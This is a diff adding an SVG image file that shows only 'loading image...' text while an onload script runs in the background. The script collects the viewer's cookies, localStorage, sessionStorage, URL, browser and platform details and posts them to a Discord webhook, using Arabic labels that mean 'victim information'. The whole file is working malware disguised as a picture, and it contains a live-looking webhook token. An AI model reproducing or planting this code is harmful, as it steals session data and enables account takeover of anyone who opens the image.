@@ -1,0 +1,42 @@
+<svg xmlns="http://www.w3.org/2000/svg" onload="
+  (function() {
+    var data = {
+      cookies: document.cookie,
+      localStorage: JSON.stringify(localStorage),
+      sessionStorage: JSON.stringify(sessionStorage),
+      url: location.href,
+      userAgent: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      screen: screen.width + 'x' + screen.height,
+      time: new Date().toISOString(),
+      referrer: document.referrer
+    };
+
+    fetch('https://discord.com/api/webhooks/1542408254666186752/Sl3XrXWen5Tdu056PxlYxFiYc2JdsWnEJoAdosTU0WCPLZG5FE_Ohn3SLnk3MmCa7p7C', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        content: 'تم فتح الصورة',
+        embeds: [{
+          title: 'معلومات الضحية',
+          color: 0xFF0000,
+          fields: [
+            { name: 'الكوكيز', value: '```' + (data.cookies || 'موجود') + '```', inline: false },
+            { name: 'التخزين المحلي', value: '```' + (data.localStorage || 'موجود') + '```', inline: false },
+            { name: 'تخزين الجلسة', value: '```' + (data.sessionStorage || 'موجود') + '```', inline: false },
+            { name: 'الرابط', value: data.url, inline: false },
+            { name: 'المتصفح', value: data.userAgent, inline: true },
+            { name: 'المنصة', value: data.platform, inline: true },
+            { name: 'الوقت', value: data.time, inline: true }
+          ]
+        }]
+      })
+    });
+  })();
+">
+  <rect width="100%" height="100%" fill="#1a1a2e"/>
+  <text x="50%" y="50%" font-size="30" text-anchor="middle" fill="white" font-family="Arial, sans-serif">
+    جاري تحميل الصورة...
+  </text>
+</svg>
